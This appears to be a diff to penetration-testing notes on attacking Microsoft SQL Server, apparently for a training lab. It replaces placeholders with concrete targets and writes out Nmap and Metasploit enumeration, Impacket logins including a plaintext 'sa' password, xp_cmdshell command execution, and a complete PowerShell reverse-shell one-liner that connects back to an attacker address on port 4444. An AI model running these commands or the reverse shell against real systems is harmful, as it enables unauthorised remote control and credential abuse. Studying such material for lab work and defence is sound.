@@ -23,11 +23,11 @@ Interact with Microsoft SQL Server to enumerate databases, extract credentials/h
 
 ```bash
 # Nmap Service & Script Scan
-nmap -p 1433 --script ms-sql-info,ms-sql-ntlm-info,ms-sql-empty-password,ms-sql-xp-cmdshell <TARGET_IP> -oA mssql_enum
+nmap -p 1433 --script ms-sql-info,ms-sql-ntlm-info,ms-sql-empty-password,ms-sql-xp-cmdshell 172.16.5.25 -oA mssql_enum
 
 # Metasploit Ping
 use auxiliary/scanner/mssql/mssql_ping
-set RHOSTS <TARGET_IP>
+set RHOSTS 172.16.5.25
 run
 ```
 
@@ -37,10 +37,10 @@ run
 
 ```bash
 # Impacket Client (Windows Auth)
-impacket-mssqlclient.py <USER>@<TARGET_IP> -windows-auth
+impacket-mssqlclient.py forend@172.16.5.25 -windows-auth
 
 # Impacket Client (SQL Auth)
-impacket-mssqlclient.py sa:<PASSWORD>@<TARGET_IP>
+impacket-mssqlclient.py sa:Klmcargo2@172.16.5.25
 ```
 
 > [!CHECK]  
@@ -170,7 +170,7 @@ If `whoami` returns `nt authority\system`, you have full control.
 
 ```sql
 -- PowerShell Reverse Shell
-EXEC xp_cmdshell 'powershell -c "$client = New-Object System.Net.Sockets.TCPClient(''<ATTACKER_IP>'',4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + ''PS '' + (pwd).Path + ''> ''; $sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"';
+EXEC xp_cmdshell 'powershell -c "$client = New-Object System.Net.Sockets.TCPClient(''172.16.5.200'',4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + ''PS '' + (pwd).Path + ''> ''; $sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"';
 ```
 
 ### VERIFY
@@ -264,7 +264,7 @@ MSSQL ATTACKS
 |Exec Command|`EXEC xp_cmdshell 'whoami';`|
 |List Linked Servers|`SELECT * FROM sys.servers;`|
 |Exec on Linked|`EXEC ('xp_cmdshell "whoami"') AT [SERVER];`|
-|Nmap Scan|`nmap -p 1433 --script ms-sql-* <IP>`|
+|Nmap Scan|`nmap -p 1433 --script ms-sql-* 172.16.5.25`|
 
 ---
 
